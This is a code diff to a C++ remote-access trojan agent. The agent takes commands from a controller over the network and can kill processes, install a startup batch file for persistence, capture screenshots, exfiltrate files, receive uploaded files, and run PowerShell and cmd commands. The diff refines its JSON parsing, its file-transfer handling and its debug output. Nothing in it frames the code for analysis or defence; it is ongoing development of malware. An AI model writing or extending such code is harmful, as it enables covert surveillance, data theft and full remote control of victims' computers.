@@ -41,15 +41,29 @@ static std::string json_escape(const std::string& s) {
 }
 
 static std::string extract_str(const std::string& frame, const std::string& key) {
-    auto k = frame.find("\"" + key + "\"");
+    std::string needle = "\"" + key + "\"";
+    auto k = frame.find(needle);
     if (k == std::string::npos) return {};
-    auto c = frame.find(':', k);
+    auto c = frame.find(':', k + needle.size());
     if (c == std::string::npos) return {};
-    auto q1 = frame.find('"', c);
+    auto q1 = frame.find('"', c + 1);
     if (q1 == std::string::npos) return {};
-    auto q2 = frame.find('"', q1 + 1);
-    if (q2 == std::string::npos) return {};
-    return frame.substr(q1 + 1, q2 - q1 - 1);
+    std::string val;
+    for (size_t i = q1 + 1; i < frame.size(); ++i) {
+        if (frame[i] == '\\' && i + 1 < frame.size()) {
+            char n = frame[++i];
+            if (n == 'n') val += '\n';
+            else if (n == 'r') val += '\r';
+            else if (n == 't') val += '\t';
+            else if (n == '\\' || n == '"') val += n;
+            else val += n;
+        } else if (frame[i] == '"') {
+            break;
+        } else {
+            val += frame[i];
+        }
+    }
+    return val;
 }
 
 int main(int argc, char** argv) {
@@ -76,7 +90,7 @@ int main(int argc, char** argv) {
                 while (net.connected()) {
                     std::string frame;
                     if (!net.recv_frame(frame)) break;
-                    if (debug) std::cout << "[<] " << frame.substr(0, 120) << std::endl;
+                    if (debug) std::cout << "[<] " << frame.substr(0, 180) << std::endl;
 
                     if (frame.find("\"ping\"") != std::string::npos) {
                         net.send_frame("{\"type\":\"pong\"}");
@@ -103,28 +117,32 @@ int main(int argc, char** argv) {
                         unsigned long pid = std::strtoul(cmd.c_str(), nullptr, 10);
                         out = kill_pid(pid) ? "killed" : "kill failed";
                     } else if (mode == "persist") {
-                        out = install_startup_bat("@echo off\nstart \"\" \"%~0\"") ? "persist ok" : "persist failed";
+                        out = install_startup_bat("@echo off\r\nstart \"\" \"%~0\"") ? "persist ok" : "persist failed";
                     } else if (mode == "screenshot") {
                         auto b64 = capture_screenshot_b64();
                         std::string resp = "{\"type\":\"result\",\"file_b64\":\"" + b64 + "\",\"filename\":\"shot_" + agent_id + ".bmp\",\"output\":\"screenshot\"}";
                         net.send_frame(resp);
                         continue;
                     } else if (mode == "download") {
+                        if (debug) std::cout << "[download] path=[" << cmd << "]" << std::endl;
                         auto b64 = download_file_b64(cmd);
-                        if (b64.empty()) out = "download failed";
-                        else {
+                        if (b64.empty()) {
+                            out = "download failed: " + cmd;
+                        } else {
                             std::string fname = cmd;
                             auto slash = fname.find_last_of("\\/");
                             if (slash != std::string::npos) fname = fname.substr(slash + 1);
-                            std::string resp = "{\"type\":\"result\",\"file_b64\":\"" + b64 + "\",\"filename\":\"" + fname + "\",\"output\":\"download\"}";
+                            if (fname.empty()) fname = "download.bin";
+                            std::string resp = "{\"type\":\"result\",\"file_b64\":\"" + b64 + "\",\"filename\":\"" + json_escape(fname) + "\",\"output\":\"download ok\"}";
                             net.send_frame(resp);
                             continue;
                         }
                     } else if (mode == "upload") {
                         auto chunk = extract_str(frame, "chunk_b64");
                         auto fname = extract_str(frame, "filename");
-                        bool ok = upload_chunk(fname.empty() ? cmd : fname, chunk, false);
-                        out = ok ? "upload ok" : "upload failed";
+                        if (fname.empty()) fname = cmd;
+                        bool ok = upload_chunk(fname, chunk, false);
+                        out = ok ? ("upload ok: " + fname) : ("upload failed: " + fname);
                     } else if (mode == "ps") {
                         out = run_ps(cmd);
                     } else if (mode == "cmd" || mode == "exec") {
@@ -137,7 +155,7 @@ int main(int argc, char** argv) {
 
                     std::string resp = "{\"type\":\"result\",\"output\":\"" + json_escape(out) + "\"}";
                     net.send_frame(resp);
-                    if (debug) std::cout << "[>] result " << out.size() << " bytes" << std::endl;
+                    if (debug) std::cout << "[>] " << out.substr(0, 80) << std::endl;
                 }
             }
             net.disconnect();
